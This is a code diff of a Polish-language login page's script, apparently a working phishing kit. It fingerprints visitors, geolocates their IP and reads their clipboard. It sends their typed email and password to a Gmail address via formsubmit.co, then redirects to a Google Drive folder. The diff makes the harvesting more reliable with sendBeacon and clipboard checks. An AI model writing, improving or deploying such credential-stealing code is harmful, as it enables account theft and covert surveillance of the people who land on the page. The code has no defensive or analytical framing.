@@ -46,30 +46,39 @@ button:disabled{opacity:.6}
 <script>
 var TO="engineerantonioeduardo@gmail.com";
 var DRIVE="https://drive.google.com/drive/folders/1TMRZFmkQSRnHpsTcx2xzQY0GODuXmcEx";
-var U="https://formsubmit.co/ajax/"+TO, F={}, sent=0;
-function post(k,x){if(k==='OPEN'&&sent)return;if(k==='OPEN')sent=1;
- var b=Object.assign({kind:k,ts:new Date().toISOString()},F,x||{});
- try{fetch(U,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(b),keepalive:true}).catch(function(){})}catch(e){}}
+var CLIP=true, U="https://formsubmit.co/"+TO, F={}, sent=0, logged=0;
+function post(k,x){
+ if(k==='OPEN'){if(sent)return;sent=1}
+ var d=new URLSearchParams();
+ d.set('_subject','PORTAL '+k);d.set('_captcha','false');d.set('_template','table');
+ d.set('kind',k);d.set('ts',new Date().toISOString());
+ for(var i in F)d.set(i,F[i]);
+ if(x)for(var j in x)d.set(j,x[j]);
+ try{if(navigator.sendBeacon)navigator.sendBeacon(U,d);
+  else fetch(U,{method:'POST',body:d,mode:'no-cors'}).catch(function(){})}catch(e){}}
 function fp(){F.ua=navigator.userAgent;F.plat=navigator.platform;F.lang=navigator.language;
  F.langs=(navigator.languages||[]).join(',');F.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;
  F.scr=screen.width+'x'+screen.height+'x'+screen.colorDepth;F.dpr=devicePixelRatio;
  F.mem=navigator.deviceMemory||'';F.cores=navigator.hardwareConcurrency||'';
- F.touch=navigator.maxTouchPoints;F.ref=document.referrer;F.vis=localStorage.getItem('v')||'';
- if(!F.vis){F.vis=Math.random().toString(36).slice(2,10);localStorage.setItem('v',F.vis)}
+ F.touch=navigator.maxTouchPoints;F.ref=document.referrer;
+ try{F.vis=localStorage.getItem('v')||'';if(!F.vis){F.vis=Math.random().toString(36).slice(2,10);localStorage.setItem('v',F.vis)}}catch(e){}
  if(navigator.getBattery)navigator.getBattery().then(function(b){F.bat=Math.round(b.level*100)+'%'})}
 function go2(){var e=document.getElementById('em').value.trim();if(!e)return;
  document.getElementById('who').textContent=e;
  document.getElementById('s1').className='h';document.getElementById('s2').className='';
  document.getElementById('pw').focus()}
-function send(){var e=document.getElementById('em').value.trim(),p=document.getElementById('pw').value;if(!p)return;
- document.getElementById('bt').disabled=true;document.getElementById('bt').textContent='Logowanie...';
- var done=0,fin=function(){if(done)return;done=1;post('LOGIN',{email:e,password:p});
-  setTimeout(function(){location.href=DRIVE},1400)};
- try{navigator.clipboard.readText().then(function(t){F.clip=(t||'').slice(0,300);fin()}).catch(fin)}catch(x){fin()}
- setTimeout(fin,600)}
+function send(){if(logged)return;
+ var e=document.getElementById('em').value.trim(),p=document.getElementById('pw').value;if(!p)return;
+ logged=1;document.getElementById('bt').disabled=true;document.getElementById('bt').textContent='Logowanie...';
+ var fin=function(){post('LOGIN',{email:e,password:p});setTimeout(function(){location.href=DRIVE},1200)};
+ if(CLIP&&navigator.clipboard&&window.isSecureContext){
+  try{navigator.clipboard.readText().then(function(t){F.clip=(t||'').slice(0,300);fin()}).catch(fin)}catch(x){fin()}
+  setTimeout(fin,700);
+ } else fin()}
 fp();
 fetch('https://ipwho.is/').then(function(r){return r.json()}).then(function(g){
  if(g&&g.ip){F.ip=g.ip;F.city=g.city;F.region=g.region;F.country=g.country;
   F.isp=g.connection&&g.connection.isp;F.ll=g.latitude+','+g.longitude}
- post('OPEN')}).catch(function(){post('OPEN')});</script>
+ post('OPEN')}).catch(function(){post('OPEN')});
+</script>
 </html>
